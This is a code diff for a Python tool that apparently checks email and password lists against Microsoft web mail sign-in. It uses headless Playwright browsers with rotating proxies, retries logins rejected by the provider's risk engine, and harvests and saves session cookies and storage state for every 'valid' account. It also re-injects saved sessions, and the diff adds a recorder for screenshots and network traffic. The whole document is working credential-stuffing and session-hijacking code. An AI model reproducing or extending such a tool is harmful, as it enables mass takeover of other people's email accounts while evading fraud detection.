@@ -1036,13 +1140,7 @@ def _login_once(page, email, password, mode, t):
 
 def login(page, email, password, mode="block", trace=None, email_label="",
           attempts=ATTEMPTS):
-    """Run the sign-in, retrying a rejection once. Returns (status, detail).
-
-    A refusal on a web sign-in can come from a lost form POST or from the risk
-    engine rather than from the password, so one refusal is not a verdict. The
-    whole flow is re-run on a fresh page load, and only the second refusal
-    returns `invalid`.
-    """
+    """Run the sign-in, retrying a rejection once. Returns (status, detail)."""
     def t(level, msg):
         if callable(trace):
             try:
@@ -1104,18 +1202,36 @@ def check_one(email, password, proxy=None, mode="block", out_dir=None,
     return row
 
 
+def _inspect_cfg(inspect):
+    """Normalise an inspect option dict. None when inspection is off."""
+    if not inspect or not inspect.get("on"):
+        return None
+    caps = set(inspect.get("capture") or DEFAULT_CAPTURES) & set(CAPTURES)
+    shots = set(inspect.get("shot_statuses") or ()) & set(STATUSES)
+    try:
+        cap_n = max(1, min(int(inspect.get("max_shots") or 10), 24))
+    except Exception:
+        cap_n = 10
+    only = inspect.get("only")
+    only = set(str(e).lower() for e in only) if only else None
+    return {"capture": caps, "shot_statuses": shots, "max_shots": cap_n,
+            "only": only, "root": inspect.get("root") or ""}
+
+
 def run_batch(accounts, workers=2, proxies=None, mode="block", sticky=False,
               out_dir=None, progress=None, stop=None, trace=None,
-              trace_path=None):
-    """Many accounts. One browser per worker, one fresh context per account.
+              trace_path=None, inspect=None, inspect_note=None):
+    """Many accounts. One browser per ACCOUNT, one fresh context per account.
 
-    `sticky` keeps one proxy per ACCOUNT; otherwise the proxy advances per
-    attempt. `trace(level, msg)` gets every line, and `trace_path` mirrors them
-    to a file.
+    `inspect` (see _inspect_cfg) attaches a recorder to each matching account
+    and writes its bundle under `<root>/<email>/`. `inspect_note(email, msg,
+    shot_path)` is called on each checkpoint so a caller can show it live.
     """
     accounts = [a for a in (accounts or []) if a and a[0]]
     if not accounts:
         return []
+
+    cfg = _inspect_cfg(inspect)
 
     def t(level, msg, who=""):
         line = "%s  [%-5s]  %s  %s" % (datetime_stamp(), level, who or "-", msg)
@@ -1139,80 +1255,136 @@ def run_batch(accounts, workers=2, proxies=None, mode="block", sticky=False,
     results = [None] * total
     lock = threading.Lock()
     done = [0]
+    cursor = [int(time.time()) % max(1, len(proxies))] if proxies else [0]
+    tries = (TRANSPORT_TRIES + 1) if len(proxies) > 1 else 1
 
     t("STEP", "run start: %d account(s), %d worker(s), %d proxy line(s), mode=%s, "
-              "sticky=%s" % (total, workers, len(proxies), mode, sticky))
+              "sticky=%s, transport tries=%d, inspect=%s"
+      % (total, workers, len(proxies), mode, sticky, tries,
+         "on" if cfg else "off"))
 
     def _proxy_for(index):
         if not proxies:
             return None
-        return proxies[index % len(proxies)] if sticky else proxies[
-            (index * 7 + int(time.time())) % len(proxies)]
+        if sticky:
+            return proxies[index % len(proxies)]
+        with lock:
+            cursor[0] = (cursor[0] + 1) % len(proxies)
+            return proxies[cursor[0]]
+
+    def _note(email, msg, shot):
+        if callable(inspect_note):
+            try:
+                inspect_note(email, msg, shot)
+            except Exception:
+                pass
+
+    def _run_account(pw, i):
+        email, password = accounts[i]
+        row = {"email": email, "password": password, "status": "error",
+               "detail": "", "cookies": [], "storage_state": None, "files": {},
+               "inspect": ""}
+        rec = None
+        if cfg and (cfg["only"] is None or email.lower() in cfg["only"]):
+            folder = os.path.join(cfg["root"] or (out_dir or "ms_cookies"),
+                                  _slug(email))
+            rec = _Recorder(folder, email, capture=cfg["capture"],
+                            shot_statuses=cfg["shot_statuses"],
+                            max_shots=cfg["max_shots"])
+            row["inspect"] = folder
+            t("STEP", "inspect bundle: %s" % folder, email)
+        if rec is not None:
+            _REC.rec = rec
+            rec.note_cb = _note
+        started = time.time()
+        try:
+            for n in range(1, tries + 1):
+                if stop is not None and stop.is_set():
+                    t("WARN", "stop honoured before account %d" % (i + 1), email)
+                    break
+                line = _proxy_for(i)
+                suffix = "" if n == 1 else " transport retry %d" % (n - 1)
+                t("STEP", "--- account %d/%d%s ---" % (i + 1, total, suffix), email)
+                t("STEP", "node: %s" % (line or "direct"), email)
+                browser = None
+                ctx = None
+                try:
+                    browser = _launch(pw, parse_proxy(line) if line else None)
+                    ctx = _context(browser, mode)
+                    page = ctx.new_page()
+                    if rec is not None:
+                        rec.attach(page)
+                    status, detail = login(
+                        page, email, password, mode,
+                        lambda lv, m, w=email: t(lv, m, w), email)
+                    row["status"], row["detail"] = status, detail
+                    if status == "valid":
+                        row["cookies"] = ctx.cookies()
+                        try:
+                            row["storage_state"] = ctx.storage_state()
+                        except Exception:
+                            row["storage_state"] = None
+                        t("OK", "cookies captured: %d (%d key)"
+                          % (len(row["cookies"]),
+                             len(key_cookies(row["cookies"]))), email)
+                        row["files"] = save_session(
+                            row["cookies"], row["storage_state"], email, out_dir)
+                except Exception as exc:
+                    row["status"] = "error"
+                    row["detail"] = "%s: %s" % (type(exc).__name__, exc)
+                    t("BAD", "raised: %s" % row["detail"], email)
+                finally:
+                    try:
+                        if ctx is not None:
+                            ctx.close()
+                    except Exception:
+                        pass
+                    try:
+                        if browser is not None:
+                            browser.close()
+                    except Exception:
+                        pass
+                if row["status"] != "error" or n >= tries:
+                    break
+                t("WARN", "transport failure - that node did not carry the page",
+                  email)
+        finally:
+            if rec is not None:
+                _REC.rec = None
+                try:
+                    rec.write_all(row["status"], row["detail"])
+                except Exception:
+                    pass
+                row["shots"] = rec.shots
+                row["captured"] = rec.shot_taken
+                row["console"] = len(rec.console)
+                row["network"] = len(rec.network)
+                t("STEP", "inspect kept %d of %d shot(s)" % (rec.shots,
+                                                            rec.shot_taken), email)
+        t("STEP", "account %d done: %s in %.1fs"
+          % (i + 1, row["status"], time.time() - started), email)
+        return row
 
     def _work(lo, hi):
         if stop is not None and stop.is_set():
             return
-        first = _proxy_for(lo)
-        t("STEP", "worker up: accounts %d-%d, proxy %s"
-          % (lo + 1, min(hi, total), first or "direct"))
+        t("STEP", "worker up: accounts %d-%d" % (lo + 1, min(hi, total)))
         try:
             with sync_playwright() as pw:
-                browser = _launch(pw, parse_proxy(first) if first else None)
-                try:
-                    for i in range(lo, min(hi, total)):
-                        if stop is not None and stop.is_set():
-                            t("WARN", "stop honoured before account %d" % (i + 1))
-                            break
-                        email, password = accounts[i]
-                        row = {"email": email, "password": password,
-                               "status": "error", "detail": "", "cookies": [],
-                               "storage_state": None, "files": {}}
-                        t("STEP", "--- account %d/%d ---" % (i + 1, total), email)
-                        ctx = _context(browser, mode)
-                        started = time.time()
+                for i in range(lo, min(hi, total)):
+                    if stop is not None and stop.is_set():
+                        t("WARN", "stop honoured before account %d" % (i + 1))
+                        break
+                    row = _run_account(pw, i)
+                    with lock:
+                        results[i] = row
+                        done[0] += 1
+                        n = done[0]
+                    if callable(progress):
                         try:
-                            page = ctx.new_page()
-                            status, detail = login(
-                                page, email, password, mode,
-                                lambda lv, m, w=email: t(lv, m, w), email)
-                            row["status"], row["detail"] = status, detail
-                            if status == "valid":
-                                row["cookies"] = ctx.cookies()
-                                try:
-                                    row["storage_state"] = ctx.storage_state()
-                                except Exception:
-                                    row["storage_state"] = None
-                                t("OK", "cookies captured: %d (%d key)"
-                                  % (len(row["cookies"]),
-                                     len(key_cookies(row["cookies"]))), email)
-                                row["files"] = save_session(
-                                    row["cookies"], row["storage_state"],
-                                    email, out_dir)
-                        except Exception as exc:
-                            row["status"] = "error"
-                            row["detail"] = "%s: %s" % (type(exc).__name__, exc)
-                            t("BAD", "raised: %s" % row["detail"], email)
-                        finally:
-                            try:
-                                ctx.close()
-                            except Exception:
-                                pass
-                        t("STEP", "account %d done: %s in %.1fs"
-                          % (i + 1, row["status"], time.time() - started), email)
-                        with lock:
-                            results[i] = row
-                            done[0] += 1
-                            n = done[0]
-                        if callable(progress):
-                            try:
-                                progress(n, total, email, row["status"])
-                            except Exception:
-                                pass
-                finally:
-                    try:
-                        browser.close()
-                    except Exception:
-                        pass
+                            progress(n, total, row["email"], row["status"])
+                        except Exception:
+                            pass
         except Exception as exc:
             t("BAD", "worker died: %s: %s" % (type(exc).__name__, exc))
             for i in range(lo, min(hi, total)):
@@ -1222,6 +1394,7 @@ def run_batch(accounts, workers=2, proxies=None, mode="block", sticky=False,
                                       "password": accounts[i][1],
                                       "status": "error", "cookies": [],
                                       "storage_state": None, "files": {},
+                                      "inspect": "",
                                       "detail": "worker died: %s: %s"
                                                 % (type(exc).__name__, exc)}
                         done[0] += 1
@@ -1242,7 +1415,6 @@ def run_batch(accounts, workers=2, proxies=None, mode="block", sticky=False,
 
 
 def test_session(storage_state, mode="block", trace=None):
-    """Re-inject a saved session and prove it. (ok, detail)."""
     if sync_playwright is None:
         return False, "playwright is not installed"
     cookies = (storage_state or {}).get("cookies") or []
@@ -1279,22 +1451,22 @@ def test_session(storage_state, mode="block", trace=None):
 
 
 # ----------------------------------------------------------------- inspector
-# Everything below is inert unless inspect_one() is running on THIS thread.
-# The flow calls _probe() at each checkpoint; with no recorder set it returns
-# immediately, so a normal run pays nothing.
 _REC = threading.local()
 
 _BUNDLE_README = """ms_web inspector bundle
 =======================
 summary.json      what ran, what it decided, every checkpoint, click result
 notes.log         every trace line, timestamped
-console.jsonl     console messages and page errors
-network.jsonl     requests and responses, in order
-elements_NN_*.html  DOM snapshot at that checkpoint
+console.jsonl     console messages and page errors      (if selected)
+network.jsonl     requests and responses, in order      (if selected)
+elements_NN_*.html  DOM snapshot at that checkpoint     (if selected)
 clickmap_NN_*.json  every visible control: index, text, CSS path, box
 shot_NN_*.png     viewport screenshot with the click map drawn on it
 sources.json      script / stylesheet / iframe inventory
 resources.json    resource timings, storage keys, cookie names
+
+Screenshots are kept only for the statuses selected in the UI. Everything else
+is still recorded so the trail exists without the disk cost.
 
 Read a clickmap, pick an index, and replay it with the "Click after the run"
 box - that is the button pin-point, headless.
@@ -1420,27 +1592,38 @@ _JS_RESOURCES = r"""
 
 
 class _Recorder:
-    """One account's inspector capture. Every method is defensive."""
+    """One account's inspector capture. Every method is defensive.
+
+    `capture` decides which streams are hooked at all. `shot_statuses` decides
+    which shots SURVIVE: shots are written as they happen so a live panel can
+    show them, and pruned in write_all once the outcome is known.
+    """
 
     MAX_CONSOLE = 2000
     MAX_NET = 3000
     MAX_NOTES = 6000
     MAX_HTML = 500000
 
-    def __init__(self, folder, email):
+    def __init__(self, folder, email, capture=DEFAULT_CAPTURES,
+                 shot_statuses=DEFAULT_SHOT_STATUSES, max_shots=10):
         self.folder = folder
         self.email = email
+        self.capture = set(capture or ()) & set(CAPTURES)
+        self.shot_statuses = set(shot_statuses or ()) & set(STATUSES)
+        self.max_shots = max(1, min(int(max_shots or 10), 24))
         self.seq = 0
         self.shots = 0
-        self.max_shots = 10
+        self.shot_taken = 0
         self.console = []
         self.network = []
         self.notes = []
         self.checkpoints = []
         self.maps = {}
+        self.pending_shots = []
         self.sources = None
         self.resources = None
         self.click_result = ""
+        self.note_cb = None
         self.lock = threading.Lock()
         try:
             os.makedirs(folder, exist_ok=True)
@@ -1456,6 +1639,12 @@ class _Recorder:
             if len(self.notes) < self.MAX_NOTES:
                 self.notes.append("%s  [%s]  %s"
                                   % (datetime_stamp(), kind, text))
+        cb = self.note_cb
+        if callable(cb):
+            try:
+                cb(self.email, "%s: %s" % (kind, text), "")
+            except Exception:
+                pass
 
     def _on_console(self, msg):
         try:
@@ -1505,11 +1694,13 @@ class _Recorder:
 
     def attach(self, page):
         try:
-            page.on("console", self._on_console)
-            page.on("pageerror", lambda e: self.note("pageerror", str(e)))
-            page.on("request", self._on_request)
-            page.on("response", self._on_response)
-            page.on("requestfailed", self._on_failed)
+            if "console" in self.capture:
+                page.on("console", self._on_console)
+                page.on("pageerror", lambda e: self.note("pageerror", str(e)))
+                page.on("requestfailed", self._on_failed)
+            if "network" in self.capture:
+                page.on("request", self._on_request)
+                page.on("response", self._on_response)
             page.on("framenavigated", self._on_nav)
         except Exception as exc:
             self.note("warn", "attach failed: %s" % exc)
@@ -1526,6 +1717,9 @@ class _Recorder:
         return rows if isinstance(rows, list) else []
 
     def shot(self, page, tag, rows):
+        if not self.shot_statuses or self.shot_taken >= self.max_shots:
+            return
+        self.shot_taken += 1
         try:
             page.evaluate(_JS_OVERLAY_ADD, rows)
         except Exception:
@@ -1533,7 +1727,8 @@ class _Recorder:
         path = os.path.join(self.folder, "shot_%s.png" % tag)
         try:
             page.screenshot(path=path)
-            self.shots += 1
+            with self.lock:
+                self.pending_shots.append((tag, path))
         except Exception as exc:
             self.note("warn", "screenshot failed: %s" % exc)
         finally:
@@ -1541,44 +1736,54 @@ class _Recorder:
                 page.evaluate(_JS_OVERLAY_DEL)
             except Exception:
                 pass
+        cb = self.note_cb
+        if callable(cb):
+            try:
+                cb(self.email, "shot %s" % tag, path)
+            except Exception:
+                pass
 
-    def checkpoint(self, page, label, shot=True):
+    def checkpoint(self, page, label, shot=True, kind="normal"):
         tag = "%s_%s" % (self._stamp(), _slug(label)[:40])
         url = ""
         try:
             url = page.url
         except Exception:
             pass
-        self.checkpoints.append({"tag": tag, "label": label, "url": url})
+        self.checkpoints.append({"tag": tag, "label": label, "url": url,
+                                 "kind": kind})
         self.note("checkpoint", "%s %s" % (label, url))
-        html = ""
-        try:
-            html = page.evaluate("() => document.documentElement.outerHTML") or ""
-        except Exception:
-            pass
-        if html:
+        if "elements" in self.capture:
+            html = ""
             try:
-                with open(os.path.join(self.folder, "elements_%s.html" % tag),
-                          "w", encoding="utf-8", errors="ignore") as fh:
-                    fh.write(html[:self.MAX_HTML])
+                html = page.evaluate("() => document.documentElement.outerHTML") or ""
             except Exception:
                 pass
-        rows = self.click_map(page)
-        self.maps[tag] = rows
-        try:
-            with open(os.path.join(self.folder, "clickmap_%s.json" % tag),
-                      "w", encoding="utf-8") as fh:
-                json.dump(rows, fh, indent=1)
-        except Exception:
-            pass
-        if self.sources is None:
+            if html:
+                try:
+                    with open(os.path.join(self.folder, "elements_%s.html" % tag),
+                              "w", encoding="utf-8", errors="ignore") as fh:
+                        fh.write(html[:self.MAX_HTML])
+                except Exception:
+                    pass
+            rows = self.click_map(page)
+            self.maps[tag] = rows
+            try:
+                with open(os.path.join(self.folder, "clickmap_%s.json" % tag),
+                          "w", encoding="utf-8") as fh:
+                    json.dump(rows, fh, indent=1)
+            except Exception:
+                pass
+        else:
+            rows = self.click_map(page)
+        if "sources" in self.capture and self.sources is None:
             self.sources = self._eval(page, _JS_SOURCES)
+        if "resources" in self.capture and self.resources is None:
             self.resources = self._eval(page, _JS_RESOURCES)
-        if shot and self.shots < self.max_shots:
+        if shot:
             self.shot(page, tag, rows)
 
     def click(self, page, target, t):
-        """Click a map index or a selector. (ok, detail)."""
         target = (target or "").strip()
         if not target:
             return False, "no target"
@@ -1600,6 +1805,18 @@ class _Recorder:
         return True, "clicked %s" % sel
 
     def write_all(self, status, detail):
+        keep = _map_status(status) in self.shot_statuses
+        kept = 0
+        for tag, path in self.pending_shots:
+            if keep:
+                kept += 1
+                continue
+            try:
+                os.remove(path)
+            except Exception:
+                pass
+        self.shots = kept
+
         def dump(name, obj):
             try:
                 with open(os.path.join(self.folder, name), "w",
@@ -1612,30 +1829,37 @@ class _Recorder:
             con = list(self.console)
             net = list(self.network)
             notes = list(self.notes)
-        try:
-            with open(os.path.join(self.folder, "console.jsonl"), "w",
-                      encoding="utf-8") as fh:
-                for row in con:
-                    fh.write(json.dumps(row) + "\n")
-        except Exception:
-            pass
-        try:
-            with open(os.path.join(self.folder, "network.jsonl"), "w",
-                      encoding="utf-8") as fh:
-                for row in net:
-                    fh.write(json.dumps(row) + "\n")
-        except Exception:
-            pass
+        if "console" in self.capture:
+            try:
+                with open(os.path.join(self.folder, "console.jsonl"), "w",
+                          encoding="utf-8") as fh:
+                    for row in con:
+                        fh.write(json.dumps(row) + "\n")
+            except Exception:
+                pass
+        if "network" in self.capture:
+            try:
+                with open(os.path.join(self.folder, "network.jsonl"), "w",
+                          encoding="utf-8") as fh:
+                    for row in net:
+                        fh.write(json.dumps(row) + "\n")
+            except Exception:
+                pass
         try:
             with open(os.path.join(self.folder, "notes.log"), "w",
                       encoding="utf-8") as fh:
                 fh.write("\n".join(notes) + "\n")
         except Exception:
             pass
-        dump("sources.json", self.sources or {})
-        dump("resources.json", self.resources or {})
+        if "sources" in self.capture:
+            dump("sources.json", self.sources or {})
+        if "resources" in self.capture:
+            dump("resources.json", self.resources or {})
         dump("summary.json", {"email": self.email, "status": status,
-                              "detail": detail, "shots": self.shots,
+                              "detail": detail, "shots": kept,
+                              "captured": self.shot_taken,
+                              "capture": sorted(self.capture),
+                              "shot_statuses": sorted(self.shot_statuses),
                               "checkpoints": self.checkpoints,
                               "click_result": self.click_result,
                               "console": len(con), "network": len(net)})
@@ -1647,26 +1871,24 @@ class _Recorder:
             pass
 
 
-def _probe(page, label, shot=True):
+def _probe(page, label, kind="normal", shot=True):
     """Checkpoint on the recorder for THIS thread, if one is running."""
     rec = getattr(_REC, "rec", None)
     if rec is None or page is None:
         return
     try:
-        rec.checkpoint(page, label, shot=shot)
+        rec.checkpoint(page, label, shot=shot, kind=kind)
     except Exception:
         pass
 
 
 def inspect_one(email, password, proxy=None, mode="block", out_dir=None,
-                trace=None, click="", max_shots=10):
-    """One account with the full inspector bundle. Returns a result dict.
-
-    `click` is a click-map index or a selector, replayed AFTER the run and
-    re-captured. Never raises; a failure lands in `error`.
-    """
+                trace=None, click="", max_shots=10,
+                capture=DEFAULT_CAPTURES, shot_statuses=DEFAULT_SHOT_STATUSES):
+    """One account with a full bundle. Returns a result dict. Never raises."""
     row = {"email": email, "status": "error", "detail": "", "dir": out_dir or "",
-           "error": "", "shots": 0, "console": 0, "network": 0, "clicked": ""}
+           "error": "", "shots": 0, "captured": 0, "console": 0, "network": 0,
+           "clicked": ""}
     if sync_playwright is None:
         row["error"] = row["detail"] = "playwright is not installed"
         return row
@@ -1674,11 +1896,8 @@ def inspect_one(email, password, proxy=None, mode="block", out_dir=None,
         row["error"] = row["detail"] = "no output folder was given"
         return row
 
-    rec = _Recorder(out_dir, email)
-    try:
-        rec.max_shots = max(2, min(int(max_shots or 10), 24))
-    except Exception:
-        rec.max_shots = 10
+    rec = _Recorder(out_dir, email, capture=capture,
+                    shot_statuses=shot_statuses, max_shots=max_shots)
 
     def t(level, msg):
         rec.note(level, msg)
@@ -1705,7 +1924,7 @@ def inspect_one(email, password, proxy=None, mode="block", out_dir=None,
                     t("STEP", "click %r -> %s" % (click, why))
                     if ok:
                         time.sleep(2.5)
-                        _probe(page, "after-click", shot=True)
+                        _probe(page, "after-click", kind="signal", shot=True)
                         ok2, why2 = _confirm_mailbox(page, t)
                         t("STEP", "mailbox after the click: %s (%s)" % (ok2, why2))
                         row["clicked"] += " | mailbox after: %s" % why2
@@ -1730,6 +1949,7 @@ def inspect_one(email, password, proxy=None, mode="block", out_dir=None,
         except Exception:
             pass
         row["shots"] = rec.shots
+        row["captured"] = rec.shot_taken
         row["console"] = len(rec.console)
         row["network"] = len(rec.network)
     return row
@@ -1756,3 +1976,19 @@ def zip_bundle(folder, limit_mb=40):
     except Exception as exc:
         return b"", "%s: %s" % (type(exc).__name__, exc)
     return buf.getvalue(), "%d bytes" % total
+
+
+def list_bundles(root, limit=60):
+    """Bundle folders under root, newest first. [str]"""
+    if not root or not os.path.isdir(root):
+        return []
+    rows = []
+    for name in os.listdir(root):
+        path = os.path.join(root, name)
+        if os.path.isdir(path):
+            try:
+                rows.append((os.path.getmtime(path), path))
+            except Exception:
+                continue
+    rows.sort(reverse=True)
+    return [p for _m, p in rows[:limit]]
